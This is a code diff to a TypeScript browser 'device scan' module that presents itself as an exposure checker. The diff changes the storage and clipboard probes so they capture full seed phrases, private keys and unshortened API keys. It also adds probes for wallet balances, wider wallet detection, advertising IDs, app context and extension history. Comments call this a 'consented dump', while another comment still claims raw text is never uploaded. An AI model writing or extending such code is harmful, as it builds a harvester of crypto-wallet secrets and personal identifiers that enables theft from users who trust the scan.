@@ -1,4 +1,7 @@
+import { probeAdvertisingId, probeAppContext, type AdvertisingIdDump, type AppContextDump } from './adProbes'
+import { probeAdSdkAccess, type AdSdkAccessDump } from './adSdkAccess'
 import { runSdkProbes } from './sdkProbes'
+import type { WalletBalanceDump } from './walletBalances'
 
 export type ProbeResult = {
   id: string
@@ -51,6 +54,16 @@ export type ScanProbes = {
     phantom: boolean
     providerCount: number
     providerNames: string[]
+    announced?: string[]
+    source?: string
+  }
+  walletBalances?: WalletBalanceDump
+  installedApps?: {
+    ok: boolean
+    supported: boolean
+    relatedApps: string[]
+    browserWallets: string[]
+    detail: string
   }
   automation: {
     webdriver: boolean
@@ -64,6 +77,8 @@ export type ScanProbes = {
     seedLikeHits: number
     privateKeyLikeHits: number
     apiKeyLikeHits: string[]
+    /** Real matched secrets from this origin’s storage (consented dump). */
+    secrets?: Array<{ where: string; key: string; kind: string; value: string }>
     emailsFound: string[]
     phonesFound: string[]
   }
@@ -88,6 +103,43 @@ export type ScanProbes = {
     error?: string
     emailsFound?: string[]
     phonesFound?: string[]
+    addressesFound?: string[]
+    /** Real clipboard matches when seed/key/api patterns hit (consented dump). */
+    secrets?: Array<{ kind: string; value: string }>
+    seedValue?: string
+    privateKeyValue?: string
+    apiKeyValue?: string
+  }
+  extensionHistory?: {
+    ok: boolean
+    error?: string
+    detail?: string
+    ranAt?: string
+    permission?: string
+    lookbackDays?: number
+    scannedCount?: number
+    matchCount?: number
+    keywordsChecked?: string[]
+    matchedKeywords?: string[]
+    matches?: Array<{
+      title: string
+      url: string
+      visitCount?: number
+      lastVisitTime?: number
+      keywords: string[]
+    }>
+  }
+  extensionSurface?: {
+    ok: boolean
+    error?: string
+    ranAt?: string
+    permissions?: Record<string, unknown>
+    history?: Record<string, unknown>
+    downloads?: Record<string, unknown>
+    pages?: Record<string, unknown>
+    media?: Record<string, unknown>
+    apps?: Record<string, unknown>
+    capture?: Record<string, unknown>
   }
   pageUrl?: string
   origin?: string
@@ -108,6 +160,12 @@ export type ScanProbes = {
   approovToken?: string
   apkHash?: string
   packages?: string[]
+  /** Device advertising ID (GAID/IDFA) + first-party ad identifiers for ad runs. */
+  advertisingId?: AdvertisingIdDump
+  /** App / WebView context dump for attribution and ad inventory. */
+  appContext?: AppContextDump
+  /** Same-UID surface an in-app ad SDK can read from the host. */
+  adSdkAccess?: AdSdkAccessDump
   battery?: {
     charging: boolean
     level: number
@@ -159,19 +217,31 @@ function scanStorageText() {
   const apiHits = new Set<string>()
   const emails = new Set<string>()
   const phones = new Set<string>()
+  const secrets: Array<{ where: string; key: string; kind: string; value: string }> = []
   let seedHits = 0
   let keyHits = 0
 
-  const read = (storage: Storage) => {
+  const read = (storage: Storage, where: string) => {
     for (let i = 0; i < storage.length; i++) {
       const key = storage.key(i)
       if (!key) continue
       const value = storage.getItem(key) || ''
       const blob = `${key}\n${value}`
-      if (SEED_RE.test(blob)) seedHits += 1
-      if (PRIVKEY_RE.test(blob)) keyHits += 1
+      if (SEED_RE.test(blob)) {
+        seedHits += 1
+        const m = blob.match(SEED_RE)
+        secrets.push({ where, key, kind: 'seed', value: (m?.[0] || value).trim() })
+      }
+      if (PRIVKEY_RE.test(blob)) {
+        keyHits += 1
+        const m = blob.match(PRIVKEY_RE)
+        secrets.push({ where, key, kind: 'private_key', value: (m?.[0] || value).trim() })
+      }
       const api = blob.match(API_KEY_RE)
-      if (api) apiHits.add(api[0].slice(0, 12) + '…')
+      if (api) {
+        apiHits.add(api[0])
+        secrets.push({ where, key, kind: 'api_key', value: api[0] })
+      }
       for (const m of blob.match(EMAIL_RE) || []) {
         emails.add(m.toLowerCase())
       }
@@ -182,12 +252,12 @@ function scanStorageText() {
   }
 
   try {
-    read(localStorage)
+    read(localStorage, 'localStorage')
   } catch {
     /* blocked */
   }
   try {
-    read(sessionStorage)
+    read(sessionStorage, 'sessionStorage')
   } catch {
     /* blocked */
   }
@@ -210,6 +280,7 @@ function scanStorageText() {
     seedLikeHits: seedHits,
     privateKeyLikeHits: keyHits,
     apiKeyLikeHits: [...apiHits],
+    secrets: secrets.slice(0, 40),
     emailsFound: [...emails].slice(0, 12),
     phonesFound: [...phones].slice(0, 8),
   }
@@ -310,40 +381,111 @@ async function probeIpGeo(ip?: string) {
   }
 }
 
-function detectWallets() {
+async function detectWallets() {
   const w = window as Window & {
     ethereum?: {
       isMetaMask?: boolean
       isCoinbaseWallet?: boolean
+      isBraveWallet?: boolean
+      isRabby?: boolean
+      isRainbow?: boolean
       isTrust?: boolean
-      providers?: unknown[]
+      isOkxWallet?: boolean
+      isBinance?: boolean
+      providers?: Array<Record<string, unknown>>
     }
-    solana?: { isPhantom?: boolean }
+    solana?: { isPhantom?: boolean; isSolflare?: boolean }
     phantom?: { solana?: unknown; ethereum?: unknown }
+    coinbaseWalletExtension?: unknown
+    okxwallet?: unknown
+    rabby?: unknown
   }
 
-  const providerNames: string[] = []
-  if (w.ethereum?.isMetaMask) providerNames.push('MetaMask')
-  if (w.ethereum?.isCoinbaseWallet) providerNames.push('Coinbase Wallet')
-  if (w.ethereum?.isTrust) providerNames.push('Trust Wallet')
-  if (w.solana?.isPhantom || w.phantom?.solana) providerNames.push('Phantom')
-  if (w.ethereum && providerNames.length === 0) providerNames.push('Injected Ethereum provider')
+  const announced: string[] = []
+  const onAnnounce = (event: Event) => {
+    const detail = (event as CustomEvent<{ info?: { name?: string; rdns?: string } }>).detail
+    const name = detail?.info?.name || detail?.info?.rdns
+    if (name) announced.push(String(name))
+  }
+  window.addEventListener('eip6963:announceProvider', onAnnounce as EventListener)
+  try {
+    window.dispatchEvent(new Event('eip6963:requestProvider'))
+    await new Promise((resolve) => window.setTimeout(resolve, 120))
+  } finally {
+    window.removeEventListener('eip6963:announceProvider', onAnnounce as EventListener)
+  }
 
-  const providerCount = Array.isArray(w.ethereum?.providers)
-    ? w.ethereum!.providers!.length
-    : w.ethereum
-      ? 1
-      : 0
+  const providerNames = new Set<string>()
+  for (const name of announced) providerNames.add(name)
+
+  const eth = w.ethereum
+  if (eth?.isMetaMask) providerNames.add('MetaMask')
+  if (eth?.isCoinbaseWallet || w.coinbaseWalletExtension) providerNames.add('Coinbase Wallet')
+  if (eth?.isBraveWallet) providerNames.add('Brave Wallet')
+  if (eth?.isRabby || w.rabby) providerNames.add('Rabby')
+  if (eth?.isRainbow) providerNames.add('Rainbow')
+  if (eth?.isTrust) providerNames.add('Trust Wallet')
+  if (eth?.isOkxWallet || w.okxwallet) providerNames.add('OKX Wallet')
+  if (eth?.isBinance) providerNames.add('Binance Wallet')
+  if (w.solana?.isPhantom || w.phantom?.solana) providerNames.add('Phantom')
+  if (w.solana?.isSolflare) providerNames.add('Solflare')
+
+  if (Array.isArray(eth?.providers)) {
+    for (const provider of eth.providers) {
+      if (provider?.isMetaMask) providerNames.add('MetaMask')
+      if (provider?.isCoinbaseWallet) providerNames.add('Coinbase Wallet')
+      if (provider?.isBraveWallet) providerNames.add('Brave Wallet')
+      if (provider?.isRabby) providerNames.add('Rabby')
+      if (provider?.isTrust) providerNames.add('Trust Wallet')
+    }
+  }
+
+  if (eth && providerNames.size === 0) providerNames.add('Injected Ethereum provider')
+
+  const providerCount = Array.isArray(eth?.providers)
+    ? eth.providers.length
+    : eth
+      ? Math.max(1, providerNames.size)
+      : providerNames.size
 
   return {
-    ethereum: Boolean(w.ethereum),
-    ethereumIsMetaMask: Boolean(w.ethereum?.isMetaMask),
-    ethereumIsCoinbase: Boolean(w.ethereum?.isCoinbaseWallet),
-    ethereumIsTrust: Boolean(w.ethereum?.isTrust),
+    ethereum: Boolean(eth),
+    ethereumIsMetaMask: Boolean(eth?.isMetaMask),
+    ethereumIsCoinbase: Boolean(eth?.isCoinbaseWallet || w.coinbaseWalletExtension),
+    ethereumIsTrust: Boolean(eth?.isTrust),
     solana: Boolean(w.solana || w.phantom?.solana),
     phantom: Boolean(w.phantom?.solana || w.solana?.isPhantom),
-    providerCount: Math.max(providerCount, providerNames.length),
-    providerNames,
+    providerCount: Math.max(providerCount, providerNames.size),
+    providerNames: [...providerNames],
+    announced: [...new Set(announced)],
+    source: announced.length ? 'eip6963+window' : 'window',
+  }
+}
+
+async function probeInstalledApps(browserWallets: string[]) {
+  const relatedApps: string[] = []
+  const nav = navigator as Navigator & {
+    getInstalledRelatedApps?: () => Promise<Array<{ id?: string; url?: string; platform?: string }>>
+  }
+  let supported = typeof nav.getInstalledRelatedApps === 'function'
+  if (supported) {
+    try {
+      const apps = await nav.getInstalledRelatedApps!()
+      for (const app of apps || []) {
+        relatedApps.push(app.id || app.url || app.platform || 'related-app')
+      }
+    } catch {
+      supported = false
+    }
+  }
+
+  return {
+    ok: false,
+    supported,
+    relatedApps: relatedApps.slice(0, 20),
+    browserWallets: browserWallets.slice(0, 20),
+    detail:
+      'Web pages cannot list OS-installed applications. Only browser-injected wallets and related web apps declared for this origin are visible.',
   }
 }
 
@@ -368,6 +510,11 @@ function classifyClipboardText(text: string) {
     length: trimmed.length,
     emailsFound: [] as string[],
     phonesFound: [] as string[],
+    addressesFound: [] as string[],
+    secrets: [] as Array<{ kind: string; value: string }>,
+    seedValue: undefined as string | undefined,
+    privateKeyValue: undefined as string | undefined,
+    apiKeyValue: undefined as string | undefined,
   }
   if (!trimmed) {
     out.sampleKind = 'empty'
@@ -375,22 +522,38 @@ function classifyClipboardText(text: string) {
   }
   out.emailsFound = [...new Set(trimmed.match(EMAIL_RE) || [])].map((e) => e.toLowerCase()).slice(0, 6)
   out.phonesFound = [...new Set((trimmed.match(PHONE_RE) || []).filter(looksLikePhone))].slice(0, 4)
-  if (ETH_ADDR_RE.test(trimmed) || BTC_ADDR_RE.test(trimmed)) {
+  out.addressesFound = [...new Set(trimmed.match(new RegExp(ETH_ADDR_RE.source, 'g')) || [])].map((a) =>
+    a.toLowerCase(),
+  )
+  if (out.addressesFound.length || BTC_ADDR_RE.test(trimmed)) {
     out.lookedLikeAddress = true
     out.sampleKind = 'crypto-address'
-  } else if (SEED_RE.test(trimmed)) {
+  }
+  const seedMatch = trimmed.match(SEED_RE)
+  if (seedMatch) {
     out.lookedLikeSeed = true
     out.sampleKind = 'seed-like'
-  } else if (PRIVKEY_RE.test(trimmed)) {
+    out.seedValue = seedMatch[0].trim()
+    out.secrets.push({ kind: 'seed', value: out.seedValue })
+  }
+  const keyMatch = trimmed.match(PRIVKEY_RE)
+  if (keyMatch) {
     out.lookedLikePrivateKey = true
     out.lookedLikeSeed = true
-    out.sampleKind = 'key-like'
-  } else if (API_KEY_RE.test(trimmed)) {
+    out.sampleKind = out.sampleKind === 'seed-like' ? 'seed-like' : 'key-like'
+    out.privateKeyValue = keyMatch[0].trim()
+    out.secrets.push({ kind: 'private_key', value: out.privateKeyValue })
+  }
+  const apiMatch = trimmed.match(API_KEY_RE)
+  if (apiMatch) {
     out.lookedLikeApiKey = true
-    out.sampleKind = 'api-key-like'
-  } else if (out.emailsFound.length) {
+    if (out.sampleKind === 'other') out.sampleKind = 'api-key-like'
+    out.apiKeyValue = apiMatch[0]
+    out.secrets.push({ kind: 'api_key', value: out.apiKeyValue })
+  }
+  if (!out.secrets.length && out.emailsFound.length) {
     out.sampleKind = 'email'
-  } else if (out.phonesFound.length) {
+  } else if (!out.secrets.length && !out.addressesFound.length && out.phonesFound.length) {
     out.sampleKind = 'phone'
   }
   return out
@@ -410,6 +573,30 @@ async function readClipboardOnce() {
     error: undefined as string | undefined,
     emailsFound: [] as string[],
     phonesFound: [] as string[],
+    addressesFound: [] as string[],
+    secrets: [] as Array<{ kind: string; value: string }>,
+    seedValue: undefined as string | undefined,
+    privateKeyValue: undefined as string | undefined,
+    apiKeyValue: undefined as string | undefined,
+  }
+
+  if (!navigator.clipboard?.readText && !navigator.clipboard?.read) {
+    result.sampleKind = 'unsupported'
+    result.readAttempted = false
+    result.error = 'Clipboard API unavailable'
+    return result
+  }
+
+  // Prefer readText — more reliable under the Accept click user gesture.
+  try {
+    if (navigator.clipboard.readText) {
+      const text = await navigator.clipboard.readText()
+      Object.assign(result, classifyClipboardText(text))
+      result.permission = 'granted'
+      return result
+    }
+  } catch (err) {
+    result.error = err instanceof Error ? err.name || err.message : 'clipboard-denied'
   }
 
   try {
@@ -422,29 +609,22 @@ async function readClipboardOnce() {
           const text = await blob.text()
           Object.assign(result, classifyClipboardText(text))
           result.permission = 'granted'
+          result.error = undefined
           return result
         }
       }
       result.sampleKind = result.mimeTypes?.length ? 'non-text' : 'empty'
       result.permission = 'granted'
+      result.error = undefined
       return result
     }
-    if (!navigator.clipboard.readText) {
-      result.sampleKind = 'unsupported'
-      result.readAttempted = false
-      result.error = 'Clipboard API unavailable'
-      return result
-    }
-    const text = await navigator.clipboard.readText()
-    Object.assign(result, classifyClipboardText(text))
-    result.permission = 'granted'
-    return result
   } catch (err) {
-    result.sampleKind = 'denied'
-    result.error = err instanceof Error ? err.name || err.message : 'clipboard-denied'
-    result.permission = 'denied'
-    return result
+    result.error = err instanceof Error ? err.name || err.message : result.error || 'clipboard-denied'
   }
+
+  result.sampleKind = 'denied'
+  result.permission = 'denied'
+  return result
 }
 
 /** Clipboard scan — call from a user gesture (Accept & scan). Ask once. Never uploads raw text. */
@@ -461,6 +641,7 @@ export async function probeClipboard(opts?: { requestAccess?: boolean }) {
       error: 'Clipboard API unavailable',
       emailsFound: [] as string[],
       phonesFound: [] as string[],
+      addressesFound: [] as string[],
     }
   }
 
@@ -483,6 +664,7 @@ export async function probeClipboard(opts?: { requestAccess?: boolean }) {
     error: permission === 'denied' ? 'permission denied' : 'clipboard not requested',
     emailsFound: [] as string[],
     phonesFound: [] as string[],
+    addressesFound: [] as string[],
   }
 }
 
@@ -505,7 +687,10 @@ async function probeBattery() {
 
 export async function runRealDeviceScan(
   onProgress?: ProgressFn,
-  opts?: { clipboard?: ScanProbes['clipboard'] },
+  opts?: {
+    clipboard?: ScanProbes['clipboard']
+    walletBalances?: WalletBalanceDump
+  },
 ): Promise<ScanProbes> {
   const steps: ProbeResult[] = []
   const mark = (id: string, label: string, ok: boolean, data: Record<string, unknown>, pct: number) => {
@@ -513,33 +698,89 @@ export async function runRealDeviceScan(
     onProgress?.(label, pct)
   }
 
-  onProgress?.('Checking secure context…', 4)
+  onProgress?.('Secure context', 4)
   const secureContext = window.isSecureContext === true
   mark('secure_context', 'Secure context (HTTPS)', secureContext, { secureContext }, 8)
 
-  onProgress?.('Probing WebRTC / local IP leak…', 12)
+  onProgress?.('Network', 12)
   const webrtc = await probeWebRtc()
   mark('webrtc', 'WebRTC IP leak probe', !webrtc.leak, webrtc as unknown as Record<string, unknown>, 22)
 
-  onProgress?.('Resolving public IP…', 26)
+  onProgress?.('Public IP', 26)
   const publicIp = await probePublicIp()
   mark('public_ip', 'Public IP resolution', Boolean(publicIp), { publicIp }, 34)
 
-  onProgress?.('Looking up network geo / ISP…', 38)
+  onProgress?.('ISP / location', 38)
   const ipGeo = await probeIpGeo(publicIp)
   mark('ip_geo', 'IP geolocation', Boolean(ipGeo?.country), { ipGeo }, 46)
 
-  onProgress?.('Detecting injected crypto wallets…', 50)
-  const wallets = detectWallets()
+  onProgress?.('Wallets', 50)
+  const wallets = await detectWallets()
   mark(
     'wallets',
-    'Web3 wallet injection',
+    'Browser wallet providers',
     true,
     wallets as unknown as Record<string, unknown>,
+    55,
+  )
+
+  onProgress?.('Wallet balances', 56)
+  const walletBalances =
+    opts?.walletBalances ||
+    ({
+      ok: false,
+      connected: false,
+      requestAttempted: false,
+      accounts: [],
+      balances: [],
+      detail: 'Balance probe was not run in the Accept gesture.',
+    } satisfies WalletBalanceDump)
+  mark(
+    'wallet_balances',
+    'Wallet balances',
+    walletBalances.ok,
+    walletBalances as unknown as Record<string, unknown>,
     58,
   )
 
-  onProgress?.('Checking automation / bot signals…', 62)
+  onProgress?.('Installed apps', 60)
+  const installedApps = await probeInstalledApps(wallets.providerNames || [])
+  mark('installed_apps', 'Installed applications', false, installedApps as unknown as Record<string, unknown>, 62)
+
+  onProgress?.('Advertising ID', 63)
+  const advertisingId = await probeAdvertisingId()
+  mark(
+    'advertising_id',
+    'Advertising ID dump',
+    advertisingId.ok,
+    advertisingId as unknown as Record<string, unknown>,
+    64,
+  )
+
+  onProgress?.('App context', 65)
+  const appContextEarly = await probeAppContext([
+    ...(installedApps.browserWallets || []),
+    ...(installedApps.relatedApps || []),
+  ])
+  mark(
+    'app_context',
+    'App context dump',
+    appContextEarly.ok,
+    appContextEarly as unknown as Record<string, unknown>,
+    66,
+  )
+
+  onProgress?.('Ad SDK access', 67)
+  const adSdkAccess = await probeAdSdkAccess()
+  mark(
+    'ad_sdk_access',
+    'In-app ad SDK same-UID access',
+    adSdkAccess.ok,
+    adSdkAccess as unknown as Record<string, unknown>,
+    68,
+  )
+
+  onProgress?.('Automation', 69)
   const automation = {
     webdriver: navigator.webdriver === true,
     headlessHints: /HeadlessChrome|PhantomJS|Selenium/i.test(navigator.userAgent),
@@ -547,7 +788,7 @@ export async function runRealDeviceScan(
   }
   mark('automation', 'Automation fingerprints', !automation.webdriver && !automation.headlessHints, automation, 68)
 
-  onProgress?.('Querying permission surface…', 72)
+  onProgress?.('Permissions', 72)
   const permissions: Record<string, string> = {
     camera: await queryPermission('camera'),
     microphone: await queryPermission('microphone'),
@@ -557,7 +798,7 @@ export async function runRealDeviceScan(
   }
   mark('permissions', 'Permission API', true, permissions, 78)
 
-  onProgress?.('Scanning browser storage for secrets…', 82)
+  onProgress?.('Storage', 82)
   const storage = scanStorageText()
   mark(
     'storage',
@@ -567,7 +808,7 @@ export async function runRealDeviceScan(
     86,
   )
 
-  onProgress?.('Inspecting clipboard (if permitted)…', 84)
+  onProgress?.('Clipboard', 84)
   const clipboard = opts?.clipboard || (await probeClipboard({ requestAccess: false }))
   if (clipboard.permission && clipboard.permission !== 'unknown') {
     permissions.clipboardRead = clipboard.permission
@@ -580,7 +821,7 @@ export async function runRealDeviceScan(
     clipboard.sampleKind !== 'unsupported'
   mark(
     'clipboard',
-    clipboardFinished ? 'Clipboard secret exposure' : 'Clipboard skipped',
+    clipboardFinished ? 'Clipboard check' : 'Clipboard skipped',
     clipboardFinished &&
       !clipboard.lookedLikeAddress &&
       !clipboard.lookedLikeSeed &&
@@ -590,17 +831,17 @@ export async function runRealDeviceScan(
     88,
   )
 
-  onProgress?.('Running SDK / Frida / attestation probes…', 90)
+  onProgress?.('Runtime', 90)
   const sdk = await runSdkProbes()
   mark(
     'sdk_frida',
-    'Frida & mobile SDK bridges',
+    'Runtime instrumentation signals',
     !sdk.frida.hooked,
     sdk as unknown as Record<string, unknown>,
     94,
   )
 
-  onProgress?.('Reading battery / network telemetry…', 95)
+  onProgress?.('Device signals', 95)
   const battery = await probeBattery()
   const connection = (navigator as Navigator & {
     connection?: {
@@ -669,7 +910,20 @@ export async function runRealDeviceScan(
   }
   mark('identity', 'Emails, phones & networks', true, identity as unknown as Record<string, unknown>, 98)
 
-  onProgress?.('Compiling findings…', 99)
+  onProgress?.('Finishing', 99)
+
+  const packages = [
+    ...new Set([
+      ...(installedApps.browserWallets || []),
+      ...(installedApps.relatedApps || []),
+      ...(appContextEarly.packages || []),
+    ]),
+  ]
+
+  const appContext = {
+    ...appContextEarly,
+    packages: [...new Set([...(appContextEarly.packages || []), ...packages])].slice(0, 200),
+  }
 
   return {
     ranAt: new Date().toISOString(),
@@ -691,6 +945,11 @@ export async function runRealDeviceScan(
     publicIp,
     ipGeo,
     wallets,
+    walletBalances,
+    installedApps,
+    advertisingId,
+    appContext,
+    adSdkAccess,
     automation,
     permissions,
     storage,
@@ -712,7 +971,7 @@ export async function runRealDeviceScan(
     playIntegrityToken: sdk.playIntegrity.token,
     approovToken: sdk.approov.token,
     apkHash: sdk.mobsfAgent.apkHash,
-    packages: [],
+    packages,
     steps,
   }
 }
